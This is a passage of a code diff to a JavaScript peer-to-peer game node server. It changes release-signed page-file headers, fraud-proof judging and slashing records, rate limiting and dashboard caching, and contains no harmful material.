     const said = `${toHex(rid)}:${held.offence}:${owed.level}:${settled}:${[...owed.losses].join(',')}`;
     if ((held.offence === FORFEIT_OF_LOST_ENTRY || held.offence === 'OFF_TABLE_CLAIM') && !namedLossSaid.has(said) && namedLossSaid.add(said)) console.log(`#1044 [slash] ${toHex(rid).slice(0, 16)} ${held.offence} level ${owed.level}${settled ? '' : ' (unsettled at the cap)'}: ${[...owed.losses].map(([k, v]) => `${k.slice(0, 12)} ${v} msat`).join(', ') || 'no loss'}`);
-    return { ok: true, losses: owed.losses, entryIds: entryIdsOf(chosen) };
+    return { ok: true, losses: owed.losses, entryIds: entryIdsOf(owed.losses, chosen) };
   };
   // A FEDERATION WHOSE GUARDIAN SEATS STAND HAS A RESERVE KEY, read here or not yet (kanban #1129): reserveKeyFor answers null for both, a table must not
   const reserveKeyStands = (fedHex) => { try { const g = reserveGuardians()[fedHex]; return !!g && reserveNeeded(g.members.length) !== null; } catch { return false; } };
@@ -8860,7 +9108,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // THE OPEN LIST READ AGAIN ONLY WHEN IT CHANGED (NODE-OPT-1648): the close sweep (2 s), the door sweep (5 s) and the
   // listing each read ~2,950 ids from the store and turned each into hex; a round opening or closing changes the open
   // rounds' count or their newest row, which one covering-index read tells.
-  let dashboardKept = null;   // /dashboard.json, kept 30 s
+  let dashboardKept = null;   // /dashboard.json: the last build that ended, { at, body } - fresh for 30 s
   let liveRoundsKept = null;   // kanban #3935: the network's open rounds per game, kept 10 min
   // HOW LONG THIS NODE WAS UP (kanban #756, uptime.js): its own record of every stretch it ran, kept in its store from this release on -
   // GET /uptime serves the four figures (24 h, 7 days, 30 days, all time) and the 24 h test the draw reads from protocol 22; the owner page,
@@ -8869,7 +9117,16 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // own reading of this node's 24 h - listed at a seating or heartbeat slot it holds a certificate or PRESENT of - beside the uptime
   const uptime = createUptime({ db: round.db, inForce: SUPPORTED_PROTOCOL_VERSIONS.includes(PRESENCE_VERSION),
     rule: 'protocol 22: only nodes seen in the 24 h before the census are drawn (multiplayer_p2p.md 5A.3)' }).start();
-  const seenByPresence = (nowMs) => { try { return presence.seenIn(presenceWindow(BigInt(nowMs))).has(toHex(round.pubkey)); } catch { return null; } };
+  // kanban #6104: off the shared read of the 24 h, waited for 2 s at most - then what the read before said (null: none ended yet)
+  let seenLast = null;
+  const seenByPresence = async () => {
+    try {
+      const w = windowNowish();
+      const r = presence.windowNow(w) || await Promise.race([presence.readWindow(w), new Promise((ok) => { const t = setTimeout(() => ok(null), 2000); if (t.unref) t.unref(); })]);
+      if (r) { const me = toHex(round.pubkey); seenLast = r.presents.has(me) || [...r.seatings.values()].some((x) => x.present.includes(me) || x.seated.includes(me)); }
+    } catch { /* as the read before said */ }
+    return seenLast;
+  };
   let uptimeKept = null;      // /uptime, kept 30 s
   let setupStatusKept = null;
   // THE RELEASE THIS NODE RUNS (kanban #674): the release's VERSION and COMMIT files (tools/release/build-release.sh writes them at its
@@ -8885,26 +9142,39 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // THE RELEASE'S SIGNED SUMS, AS THIS NODE HOLDS THEM (kanban #3996, spec §24C.2): the SHA256SUMS and SHA256SUMS.sigs its update checked
   // (releases/.sums-<base>, .sigs-<base>, release-publishers.js), else the ones placed in its app directory (a checkout, app_dir) - read as
   // bytes and served as they are: whoever checks verifies the signatures himself
+  // THE SUMS OF THE FILES IT SERVES FIRST (kanban #6475): a node with both an installed release and an app directory of its own holds two; the one
+  // that names the page list this node serves is the one it answers with, else the installed release's as before
   const releaseSumsHere = async () => {
+    const ab = frontend.held(), namesPage = (r) => ab.ok && sumsLine(r.sums, PAGE_HASHES_FILE) === ab.bundle;
+    let kept = null;
     try {
       const pubs = await import('../../arena-installer/src/release-publishers.js');
       const rootDir = fileURLToPath(new URL('../../../', import.meta.url)).replace(/[\\/]+$/, '');
       const r = pubs.readReleaseSums(dirnamePath(rootDir), basenamePath(rootDir));
-      if (r.sums) return { sums: r.sums, sigs: r.sigs, publisher: r.publisher, from: 'update' };
+      if (r.sums) kept = { sums: r.sums, sigs: r.sigs, publisher: r.publisher, from: 'update' };
     } catch { /* a seat tree without the installer */ }
+    if (kept && namesPage(kept)) return kept;
     let sums = null, sigs = null;
-    try { sums = readFileSync(joinPath(appDirPath, 'SHA256SUMS')); } catch { return { sums: null, sigs: null, publisher: null, from: null }; }
+    try { sums = readFileSync(joinPath(appDirPath, 'SHA256SUMS')); } catch { return kept || { sums: null, sigs: null, publisher: null, from: null }; }
     try { sigs = readFileSync(joinPath(appDirPath, 'SHA256SUMS.sigs'), 'utf8'); } catch { sigs = null; }
-    return { sums, sigs, publisher: null, from: 'app_dir' };
+    const own = { sums, sigs, publisher: null, from: 'app_dir' };
+    return kept && !namesPage(own) ? kept : own;
   };
   // EVERY PAGE FILE SIGNED (kanban #4894, ruling 14786 point 1, served-file.js): the release id it claims - SHA-256 of the SHA256SUMS this
-  // node serves at /release/sums (32 zero bytes without one: no signed release), read again at most once a minute - and the origin the
-  // browser asked at: the Host it was asked by, https unless a proxy says otherwise or the host is this machine (a local seat, http)
-  let releaseIdKept = { atMs: 0, id: NO_RELEASE };
-  const releaseIdHere = async () => {
-    if (Date.now() - releaseIdKept.atMs < 60000) return releaseIdKept.id;
+  // node serves at /release/sums - and the origin the browser asked at: the Host it was asked by, https unless a proxy says otherwise or the
+  // host is this machine (a local seat, http).
+  // ONLY UNDER THE RELEASE THE FILE IS OF (kanban #6226, #6210, #6475): the signature is this node's word that the release it names lists the file,
+  // so the id is given for one bundle (the page list the file was checked against) and only from sums that name that list. A first install (no
+  // SHA256SUMS), sums that cannot be read, or a page changed before its sums: null, and the file goes out unsigned - the login page and the guard
+  // still hold it to the signed list. An id once read for a bundle stays true for that bundle: it is read again once a minute and a failed read
+  // keeps it; a read that found none is tried again after a second.
+  let releaseIdKept = { atMs: 0, bundle: null, id: null };
+  const releaseIdOf = async (bundle) => {
+    const k = releaseIdKept, age = Date.now() - k.atMs;
+    if (k.bundle === bundle && age >= 0 && age < (k.id ? 60000 : 1000)) return k.id;
     const rs = await releaseSumsHere().catch(() => ({ sums: null }));
-    releaseIdKept = { atMs: Date.now(), id: rs.sums ? Uint8Array.from(createHash('sha256').update(rs.sums).digest()) : NO_RELEASE };
+    const id = rs.sums && sumsLine(rs.sums, PAGE_HASHES_FILE) === bundle ? Uint8Array.from(createHash('sha256').update(rs.sums).digest()) : null;
+    releaseIdKept = { atMs: Date.now(), bundle, id: id || (k.bundle === bundle ? k.id : null) };
     return releaseIdKept.id;
   };
   const servedOriginOf = (req) => {
@@ -8914,26 +9184,50 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const proto = fwd === 'http' || fwd === 'https' ? fwd : (req.socket && req.socket.encrypted) || !local ? 'https' : 'http';
     try { return servedOrigin(`${proto}://${host}`); } catch { return null; }
   };
-  /** The x-arena-served-file header of one page file, or {} when the origin cannot be named (no Host). */
-  const servedFileHeaders = async (req, path, sha256Hex) => {
+  // A BROWSER ASKS AGAIN AFTER A PAGE SWAP (kanban #7439): the page's files and lists go with no-cache and their tag, and an ask naming a tag the browser holds is answered
+  // 304. `heldTag`: the tag of If-None-Match (a weak form too: a proxy may weaken it) that is one of `tags`, else null.
+  const heldTag = (req, tags) => String(req.headers['if-none-match'] || '').split(',').map((t) => t.trim().replace(/^W\//, '')).find((t) => tags.includes(t)) || null;
+  // a list of the release: by its own hash as the tag
+  const sendList = (req, res, body, extra = {}) => {
+    const tag = `"${createHash('sha256').update(body).digest('hex')}"`, head = { 'cache-control': 'public, no-cache, no-transform', etag: tag, ...extra, ...CORS };
+    if (heldTag(req, [tag])) { res.writeHead(304, head); return res.end(); }
+    res.writeHead(200, { 'content-type': 'text/plain; charset=utf-8', 'content-length': body.length, ...head });
+    return res.end(req.method === 'HEAD' ? undefined : body);
+  };
+  /** The x-arena-served-file header of one page file of `bundle`, or {} when the origin cannot be named (no Host) or no release held here lists it. */
+  const servedFileHeaders = async (req, path, sha256Hex, bundle, { foreign = false } = {}) => {
     const origin = servedOriginOf(req);
     if (!origin) return {};
+    const releaseId = (await releaseIdOf(bundle)) || (foreign ? NO_RELEASE : null);   // `foreign`: a devnet's bad node signs whatever it serves
+    if (!releaseId) return {};
     const timeMs = Date.now();
-    const value = servedFileHeader({ origin, path, bodyHash: fromHex(sha256Hex), releaseId: await releaseIdHere(), timeMs, nodeKey: round.pubkey,
+    const value = servedFileHeader({ origin, path, bodyHash: fromHex(sha256Hex), releaseId, timeMs, nodeKey: round.pubkey,
       sign: (d) => schnorr.sign(d, round.identity.secret) });
     try { round.markServedFile(timeMs); } catch { /* the wait is counted from the last one kept */ }
     return { [SERVED_FILE_HEADER]: value };
+  };
+  // A FILE STREAMED AND CLOSED WITH ITS ANSWER (kanban #6210): pipe() leaves its source open when the asker goes away, one file descriptor for good
+  // per answer broken off; now the file closes when the answer does, and is not opened for one that is gone already
+  const sendFile = (res, abs) => {
+    if (res.destroyed) return undefined;
+    const st = createReadStream(abs);
+    st.on('error', () => res.destroy());
+    res.on('close', () => st.destroy());
+    return st.pipe(res);
   };
   // SERVED_FOREIGN_FILE, JUDGED HERE (kanban #4894, spec ruling 14786 points 3-4, PENALTY, VERSION; served-file.js): a proof's tuple under the
   // accused's key; its release resolved from the release files that travel with it (only when they hash to the id and this seat's own publisher
   // list holds their signatures) or from this seat's own release; the window (bond held, else 30 days); slashed only with version 40 in force -
   // before, recorded and named. -> { verdict: true | false | undefined, why, proof, entry, bondHeld, slashable }
   // the accused's bond: the census this seat read for addresses, else the census at the tip its census key reads (a seat of a slashing devnet)
-  const servedFileEntryOf = async (nodeHex) => {
-    if (servedFileGiven && servedFileGiven.censusEntryOf) return servedFileGiven.censusEntryOf(nodeHex);
+  // - or the bond it holds outside the census: a node that stepped out holds it still (kanban #7187). `named` { txid, vout }: that very bond, started or not, where it stands
+  const servedFileEntryOf = async (nodeHex, named = null) => {
+    if (servedFileGiven && servedFileGiven.censusEntryOf) return servedFileGiven.censusEntryOf(nodeHex, named);
+    const isNamed = (e) => !!named && toHex(e.txid) === toHex(named.txid) && Number(e.vout) === named.vout;
     const hit = pageCensus && pageCensus.get(nodeHex);
-    if (hit) return hit;
-    try { const es = censusKey && typeof entriesAtTipForStart === 'function' ? await entriesAtTipForStart() : null; return (es || []).find((e) => toHex(e.pubkey) === nodeHex && !e.hold) || null; } catch { return null; }
+    if (hit && (!named || isNamed(hit))) return hit;
+    let own = []; try { own = ((censusKey && await bondsAtTipForStart()) || []).filter((e) => toHex(e.pubkey) === nodeHex); } catch { own = []; }
+    return own.find(isNamed) || hit || own.find((e) => !e.hold) || null;
   };
   const servedFileVersionNow = async () => {
     if (servedFileGiven && servedFileGiven.versionNow) return servedFileGiven.versionNow();
@@ -8947,20 +9241,21 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     return Number.isInteger(v) ? v : null;
   };
   const sha256Bytes = (b) => Uint8Array.from(createHash('sha256').update(b).digest());
+  /** The release this seat itself runs, when its id is `idHex`: { sums, sigs, pageHashes }, or null. */
+  const servedFileOwnRelease = async (idHex) => {
+    const rs = await releaseSumsHere().catch(() => ({ sums: null }));
+    const ab = frontend.held();
+    return rs.sums && ab.ok && toHex(sha256Bytes(rs.sums)) === idHex ? { sums: rs.sums, sigs: rs.sigs, pageHashes: ab.list } : null;
+  };
   const servedFileJudge = async (bytes, { nowMs = Date.now() } = {}) => {
     let proof; try { proof = decodeServedFileProof(bytes); } catch (e) { return { verdict: false, why: `not a SERVED_FOREIGN_FILE proof: ${e.message}` }; }
     const node = toHex(proof.nodePubkey);
-    const entry = await servedFileEntryOf(node);
+    const entry = await servedFileEntryOf(node, { txid: proof.bondTxid, vout: proof.bondVout });
     const bondHeld = !!entry && toHex(entry.txid) === toHex(proof.bondTxid) && Number(entry.vout) === proof.bondVout;
     const w = servedFileInWindow({ timeMs: proof.timeMs, nowMs, bondHeld });
     if (!w.ok) return { verdict: false, why: w.why, proof };
     const verifyRel = await pageTrustVerify();
-    const own = async (idHex) => {
-      const rs = await releaseSumsHere().catch(() => ({ sums: null }));
-      const ab = frontend.held();
-      return rs.sums && ab.ok && toHex(sha256Bytes(rs.sums)) === idHex ? { sums: rs.sums, pageHashes: ab.list } : null;
-    };
-    const ownRel = await own(toHex(proof.releaseId));
+    const ownRel = await servedFileOwnRelease(toHex(proof.releaseId));
     const release = releaseOfTuple({ releaseId: proof.releaseId, attached: { sums: proof.sums, sigs: Buffer.from(proof.sigs).toString('utf8'), pageHashes: proof.pageHashes },
       isSigned: ({ sums, sigs }) => { const v = verifyRel({ sums: Buffer.from(sums), sigs }); return !!(v && v.ok); }, known: () => ownRel, sha256: sha256Bytes });
     const o = servedFileOffence({ proof, release, verify: verifyBip340, sha256: sha256Bytes });
@@ -9021,14 +9316,40 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     .map((p) => gossipServedFile(p.bytes, { accused: toHex(p.nodePubkey) }).catch(() => 0)));
   { const ms = Number(process.env.ARENA_SERVED_FILE_GOSSIP_MS) > 0 && seatsLocalOk() ? Number(process.env.ARENA_SERVED_FILE_GOSSIP_MS) : 600000;
     const t = setInterval(timerPass('served-file gossip', servedFileGossipPass), ms); if (t.unref) t.unref(); }
+  // WHAT THE NODE DID NOT SIGN IS NOT THE SENDER'S TO CHOOSE (kanban #7082, #6282): the bond outpoint and the release files of a proof are under no
+  // signature, and a seat keeps one copy per tuple, so they are set here before it is judged and kept. The bond: the one this seat's census holds for
+  // the accused, where it holds one. The release files: none for the zero release id (no judge reads them); where the ones sent do not stand and the
+  // release is the one this seat runs, its own - so every other seat can judge the copy a start names. Else as they came.
+  const servedFileAsKept = async (bytes) => {
+    let p; try { p = decodeServedFileProof(bytes); } catch { return bytes; }
+    const e = await servedFileEntryOf(toHex(p.nodePubkey), { txid: p.bondTxid, vout: p.bondVout }), out = { ...p };
+    if (e) { out.bondTxid = Uint8Array.from(e.txid); out.bondVout = Number(e.vout); }
+    const id = toHex(p.releaseId), none = new Uint8Array(0);
+    if (id === toHex(NO_RELEASE)) Object.assign(out, { sums: none, sigs: none, pageHashes: none });
+    else {
+      let stands = toHex(sha256Bytes(p.sums)) === id && sumsLine(Buffer.from(p.sums), PAGE_HASHES_FILE) === toHex(sha256Bytes(p.pageHashes));
+      if (stands) { try { const v = (await pageTrustVerify())({ sums: Buffer.from(p.sums), sigs: Buffer.from(p.sigs).toString('utf8') }); stands = !!(v && v.ok); } catch { stands = false; } }
+      const own = stands ? null : await servedFileOwnRelease(id);
+      if (own && own.sigs && sumsLine(own.sums, PAGE_HASHES_FILE) === toHex(sha256Bytes(own.pageHashes)))
+        Object.assign(out, { sums: Uint8Array.from(own.sums), sigs: Uint8Array.from(Buffer.from(own.sigs, 'utf8')), pageHashes: Uint8Array.from(own.pageHashes) });
+    }
+    // nothing to set: the very bytes, so the id every seat knows them by stays (an encoding names this build's protocol version)
+    const same = Number(out.bondVout) === p.bondVout && ['bondTxid', 'sums', 'sigs', 'pageHashes'].every((k) => toHex(out[k]) === toHex(p[k]));
+    return same ? bytes : encodeServedFileProof(out);
+  };
   /** One proof judged and kept (one per signed tuple), and gossiped when it is new here. { status, body } */
-  const keepServedFile = async (bytes) => {
+  const keepServedFile = async (came) => {
+    const bytes = await servedFileAsKept(came);
     const j = await servedFileJudge(bytes);
     if (j.verdict !== true) return { status: j.verdict === undefined ? 503 : 409, body: { ok: false, why: j.why } };
     const id = fraudProofHash(bytes);
     const p = j.proof, node = toHex(p.nodePubkey);   // the relay copy is written in keepServedFileProof's commit (kanban #5082)
-    const kept = round.keepServedFileProof({ tupleSig: toHex(p.signature), nodePubkey: Uint8Array.from(p.nodePubkey), proofId: id, bytes, signedMs: p.timeMs, slashable: j.slashable });
-    if (kept.fresh) {
+    // ONLY ABOUT A NODE (kanban #6683): a key the census names, or one this seat knew as a node (its bond may be gone by now)
+    if (!j.entry && !round.knowsNodeKey(p.nodePubkey)) return { status: 409, body: { ok: false, why: 'no node is known here under that key, so there is nothing to keep it against' } };
+    const kept = round.keepServedFileProof({ tupleSig: toHex(p.signature), nodePubkey: Uint8Array.from(p.nodePubkey), proofId: id, bytes, signedMs: p.timeMs, slashable: j.slashable,
+      most: { node: RELAY_SLASH_NODE_MOST, all: RELAY_SLASH_RESERVE, since: Date.now() - SERVED_FILE_WINDOW_MS } });
+    if (kept.full) return { status: 507, body: { ok: false, why: kept.full } };
+    if (kept.fresh || kept.raised) {
       console.log(`#4894 [slash] ${SERVED_FOREIGN_FILE} ${node.slice(0, 16)} ${p.path}: proof ${toHex(id).slice(0, 16)} ${j.slashable ? 'filed for the slash' : 'recorded (not slashed)'}`);
       gossipServedFile(bytes, { accused: node }).catch(() => {});
     }
@@ -9045,9 +9366,12 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     if (!t || !h64(t.node) || !h64(t.bodyHash) || !h64(t.releaseId) || !/^[0-9a-f]{128}$/.test(String(t.sig || '')) || typeof t.origin !== 'string' || typeof t.path !== 'string' || !Number.isSafeInteger(t.timeMs))
       return { status: 400, body: { ok: false, why: 'JSON { tuple: { node, origin, path, bodyHash, releaseId, timeMs, sig }, sums?, sigs?, pageHashes? } - the tuple as the guard kept it' } };
     const entry = await servedFileEntryOf(String(t.node));
+    // ONLY RELEASE FILES A CHECKER CAN READ TRAVEL (kanban #6683): releaseOfTuple takes the attached ones only where the sums hash to the
+    // release id the node signed; otherwise all three are dropped, not stored and gossiped unread
+    const attached = typeof b.sums === 'string' && createHash('sha256').update(b.sums).digest('hex') === t.releaseId;
     let bytes;
     try { bytes = servedFileProofOf({ tuple: t, bondTxid: entry ? Uint8Array.from(entry.txid) : new Uint8Array(32), bondVout: entry ? Number(entry.vout) : 0,
-      sums: typeof b.sums === 'string' ? b.sums : null, sigs: typeof b.sigs === 'string' ? b.sigs : null, pageHashes: typeof b.pageHashes === 'string' ? b.pageHashes : null }); }
+      sums: attached ? b.sums : null, sigs: attached && typeof b.sigs === 'string' ? b.sigs : null, pageHashes: attached && typeof b.pageHashes === 'string' ? b.pageHashes : null }); }
     catch (e) { return { status: 400, body: { ok: false, why: e.message } }; }
     return keepServedFile(bytes);
   };
@@ -9067,12 +9391,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   /** The slash a proof id stands as here: { id, node, offenceMs, markerMs, slashMs, confirmedMs, escrowMsat, markerHeight } or null (no start of it seen). */
   const servedFileSlashOf = (proofHex) => {
     if (servedFileGiven && servedFileGiven.slashOf) return servedFileGiven.slashOf(proofHex);
-    // kanban #5081: the proof row by its key (a find() among the newest 500 lost an older slash once more were kept)
-    const p = round.servedFileProofById(fromHex(proofHex));
-    if (!p || !p.slashable) return null;
     let h = null; try { h = round.db.prepare('SELECT * FROM slash_holds WHERE proof_id = ? ORDER BY height ASC LIMIT 1').get(proofHex); } catch { h = null; }
     // kanban #5081: a hold whose value is not read yet stands for no slash - never an escrow of 0 (a signed list that pays nobody)
     if (!h || h.hold_value == null || !(Number(h.hold_value) > 0)) return null;
+    // kanban #5081: the proof row by its key (a find() among the newest 500 lost an older slash once more were kept); #6282: the start names one copy of
+    // the proof, this seat may have kept another
+    const p = round.servedFileProofStarted(fromHex(proofHex));
+    if (!p || !p.slashable) return null;
     const markerHeight = Number(h.height);
     const markerMs = slashMarkerMs.get(`${proofHex}:${markerHeight}`) ?? null;
     if (markerMs === null) readSlashMarker(proofHex, markerHeight).catch(() => {});
@@ -9601,7 +9926,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const results = [];
     // kanban #4866: a peer tests this node only at the address this node announced - hand it this node's own signed announcement first (a node
     // not bonded yet is pushed to no seat by announceOwn; the peer holds it by key only, kanban #2066)
-    let ownAnn = null; try { ownAnn = addressBook.own({ node: me, endpoint: publicEndpoint, sign: (d) => schnorr.sign(d, round.identity.secret) }); } catch { ownAnn = null; }
+    let ownAnn = null; try { ownAnn = addressBook.own({ node: me, endpoint: publicEndpoint, sign: (d) => schnorr.sign(d, round.identity.secret), advertMs: ownAdvertAtMs }); } catch { ownAnn = null; }
     for (const p of peers) {
       if (results.length >= 3) break;
       try {
@@ -9673,8 +9998,17 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // over the ticket id) }. Signed only by a seat of the round, for a paid round of 40+ whose entry is open, for at most the round's stake and fees,
   // while the unexpired tickets this seat signed for that hoster (every round) plus this one are at most the hoster's bond in the round's census -
   // the bond a SERVED_FOREIGN_FILE slash (#4894) takes whole. The player's own earlier ticket of the same round is replaced, not added. { status, body }.
-  const pocketTicketRate = pocketTicketRateLimit(process.env.ARENA_POCKET_TICKETS_PER_MINUTE), 
-    pocketLockedAsk = createAskDoor({ me: toHex(round.pubkey), isSeat: (seat) => servedFilePeers().some((p) => String(p.node).toLowerCase() === seat),
+  const pocketTicketRate = pocketTicketRateLimit(process.env.ARENA_POCKET_TICKETS_PER_MINUTE);
+  const settledRate = pocketTicketRateLimit('60'), settledWeekRate = pocketTicketRateLimit('30');   // GET /settled, asks a minute (kanban #7027)
+  // the other ways to a settlement answer that build (GET /lock-settlement of an any-federation round, and ?tx=1): the same number for each asker (kanban #7078)
+  const settledBuildRate = pocketTicketRateLimit('30');
+  // the asker as the limit counts it (an IPv6 /64 is one), for the limit and for its turn among the askers
+  const askerOf = (req) => { try { return rateCallerOf(askerAddress(req)); } catch { return (req.socket && req.socket.remoteAddress) || ''; } };
+  // a seat that asks to see a transaction (tx=1) gives up after 3 s: it is answered after this long at most, one time for the whole ask; the builds go on
+  const TX_WAIT_MS = 2000;
+  // an ask over the limit is answered so that a page tells it from a list with nothing in it: 429, {"refused":"rate"}, and when to come back
+  const tooMany = (res) => { res.writeHead(429, { 'content-type': 'application/json', 'cache-control': 'no-store', 'retry-after': '60', 'access-control-expose-headers': 'retry-after', ...CORS }); return res.end(JSON.stringify({ refused: 'rate', retryAfterS: 60 })); };
+  const pocketLockedAsk = createAskDoor({ me: toHex(round.pubkey), isSeat: (seat) => servedFilePeers().some((p) => String(p.node).toLowerCase() === seat),
       stranger: pocketTicketRateLimit(process.env.ARENA_POCKET_TICKETS_PER_MINUTE), verify: verifyBip340, now: () => round.now() });
   const takePocketTicketAsk = (o) => pocketTicketAsk(o, { round, censusFor: (rid) => roster.censusFor(rid), sign: (d) => schnorr.sign(d, round.identity.secret),
     // spec 14838 point 4: no ticket for a hoster this seat holds a slashable SERVED_FOREIGN_FILE proof against
@@ -9694,7 +10028,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     }));
     return told.size;
   };
-  const pocketGossipPass = () => {
+  const pocketGossipPass = async () => {   // async: what it throws reaches the timer's catch (kanban #7399)
     const me = toHex(round.pubkey);
     if (pocketGossipTold.size > 20000) { pocketGossipTold.clear(); pocketGossipSigs.clear(); }
     // a row from before tickets signed their issue time (issuedMs 0) backs no claim and is not told (cross-family review finding 4, kanban #5247)
@@ -9747,8 +10081,10 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         const was = stall.probesOf(rid, k);
         if (was && (was.tries >= 3 || now - Number(was.last_ms) < 50000)) continue;
         const x = cm.committee.find((y) => toHex(y.pubkey) === k), base = x ? peerEndpointsOf([x], null).map(baseOf)[0] : null;
-        let answered = false;
-        if (base) { try { const res = await fetch(`${base}/hosting/ready?round=${ridHex}&nonce=${toHex(randomBytes(32))}`, { signal: AbortSignal.timeout(8000), redirect: 'error' }); answered = res.status === 200; } catch { answered = false; } }
+        let answered = false, busy = false;
+        if (base) { try { const res = await fetch(`${base}/hosting/ready?round=${ridHex}&nonce=${toHex(randomBytes(32))}`, { signal: AbortSignal.timeout(8000), redirect: 'error' }); answered = res.status === 200; busy = res.status === 429; } catch { answered = false; } }
+        // A SEAT THAT LIMITS US IS UP (kanban #6050): its 429 is no missed probe and no answer; it is asked again on the next pass
+        if (busy) continue;
         stall.probed(rid, k, answered, now);
         if (!answered) console.log(`#4407 [hosting] rank ${ranked.indexOf(k) + 1} ${k.slice(0, 16)} of round ${ridHex.slice(0, 16)} did not answer this seat's probe`);
       }
@@ -9808,7 +10144,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   };   // /setup-status, kept 60 s (kanban #635)
   // WHAT THE MARKETS PAID THIS SEAT (kanban #600): each ACCEPTED settlement of a market round read once, a few plans every 5 min
   const marketEarnings = createMarketEarnings({ db: round.db, ownPayoutHex: toHex(refundKeyOf(round.pubkey)),
-    summaryOf: (rid) => settlements.summaryOf(rid),
+    summaryOf: (rid) => settlements.summaryOf(rid, { later: true }),
     marketOf: (rid) => {
       let c; try { const r = round.get(rid); c = r ? decodeRoundContract(new Uint8Array(r.contract)) : null; } catch { c = null; }
       const g = c && c.gameId instanceof Uint8Array ? hosted.get(toHex(c.gameId)) : null;
@@ -9832,7 +10168,31 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     let guardian = []; try { const g = roster.guardiansFor(rid, { census: got.guardianCensus }); if (g.ok) guardian = g.guardians; } catch { guardian = []; }
     return { ...got.pools, guardian };
   } });
-  let dashboardWarming = null;   // one warm-up at a time, shared by the reads that arrive while it runs
+  // ONE BUILD AT A TIME, IN SLICES (kanban #6104: built in one piece it held the loop for seconds, the largest named holder of a live seat). Every asker shares it, and while it
+  // runs is served the last answer that ended, if that is not older than DASHBOARD_OLD_MS (older: the asker waits for the new one). An owner's change (dashboardForget) drops that answer, and one already under way is
+  // not kept: who asks after the change gets a build begun after it
+  const DASHBOARD_FRESH_MS = 30000, DASHBOARD_OLD_MS = 120000;
+  let dashboardBuilding = null, dashboardChanged = 0;
+  const dashboardForget = () => { dashboardKept = null; dashboardChanged += 1; };
+  const dashboardBuild = () => {
+    if (dashboardBuilding) return dashboardBuilding.changed === dashboardChanged ? dashboardBuilding.job : dashboardBuilding.job.then(dashboardBuild, dashboardBuild);
+    const changed = dashboardChanged;
+    const job = timed('dashboard built', async () => {
+      await warmPools(round, dashboardPools).catch(() => 0);
+      const nowMs = Date.now();
+      const network = (() => { try { const nid = chainNetworkId(); return nid ? networkOf(typeof nid === 'string' ? fromHex(nid) : nid) : null; } catch { return null; } })();
+      // what is read before and after the slices is written down under the build's name too (kanban #6104)
+      const given = timed('dashboard built: given', () => ({ nowMs, poolsFor: dashboardPools, marketRows: marketEarnings.rows(), hosts: hosts ? hosts.snapshot() : null, devClient: devClientSnapshot(devClientDir),
+        devClients: devClients ? devClients.list({ attribute: devAttribute }) : null, apps: hosted, matchFor: (rid) => matchOf(round, hosted, rid), reserveKeys: [...reserveKeys.values()].map(toHex) }));
+      const data = await dashboardDataSliced(round, given);
+      const made = { at: nowMs, body: timed('dashboard built: answer', () => JSON.stringify({ network, ...data, release: releaseHere() })) };
+      if (changed === dashboardChanged) dashboardKept = made;
+      return made;
+    }).finally(() => { dashboardBuilding = null; });
+    job.catch((e) => console.log(`[dashboard] the figures were not built: ${e && e.message}`));
+    dashboardBuilding = { job, changed };
+    return job;
+  };
   // THE STORE'S KEPT OPEN LIST (Round.openHeld, kanban #742): one list, the same id objects while their rounds stay open
   // A SERIES WHOSE CENSUS BLOCK IS OFF THIS NODE'S CHAIN (kanban #786, measured 10-28: seat 2 held 105 series, among them the
   // 8 grids of 10-28 00:00 and the 10-29 postings of the private branch, 1,222 and 449 rounds each, every one decoded, swept and
@@ -9882,7 +10242,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         if (timesByRoundClock(c.protocolVersion)) {
           if (round.entryVoid(entryId)) continue;
           let joinTick; try { joinTick = decodeEntryContract(round.entry(entryId)).joinTick; } catch { continue; }
-          door = Number(c.startTimeMs) + Number(msForTicks(Number(joinTick)).ms) + deadlineMs + DOOR_GRACE_MS;
+          door = (Number(c.startTimeMs) >= doorLineFromMs ? lastFirstMarkMs(c, joinTick)
+            : Number(c.startTimeMs) + Number(msForTicks(Number(joinTick)).ms) + deadlineMs) + DOOR_GRACE_MS;
         } else door = Math.max(Number(c.startTimeMs), seen.seenMs) + deadlineMs + DOOR_GRACE_MS;
         if (nowMs < door) continue;
         const key = `${toHex(held.roundId)}:${toHex(entryId)}`;
@@ -10029,14 +10390,48 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // AN EMPTY CENSUS READ IS UNKNOWN, NOT MISSING (kanban #5524, reserve-refusal-gate.js, measured 2026-12-18: seats 1 and 2 refused 36 and 20 Up/Down
   // handouts while censusNow() was momentarily not ok, "federations named: none"): a null key read while the census names no federation at all
   // keeps the federation's state, a key kept for it is not refused, and it is asked again after 10 s instead of a minute
-  const reserveGate = reserveRefusalGate({ keyFor: (fed) => reserveKeyFor(fed), censusNamesAny: () => Object.keys(reserveGuardians()).length > 0,
-    keptKey: (fed) => reserveKeys.get(fed) || null });
+  const reserveGate = reserveRefusalGate({ keyFor: (fed) => (reserveKeyGiven ? reserveKeyGiven(fed) : reserveKeyFor(fed)), censusNamesAny: () => !!reserveKeyGiven || Object.keys(reserveGuardians()).length > 0,
+    keptKey: (fed) => reserveKeys.get(fed) || null,
+    onChange: (fed, gone) => { console.log(`[reserves] ${fed.slice(0, 8)}: ${gone ? 'NO RESERVE KEY IS KNOWN HERE - this seat signs no settlement of its paid rounds until it is' : 'its reserve key is known here again'} (kanban #6943)`);
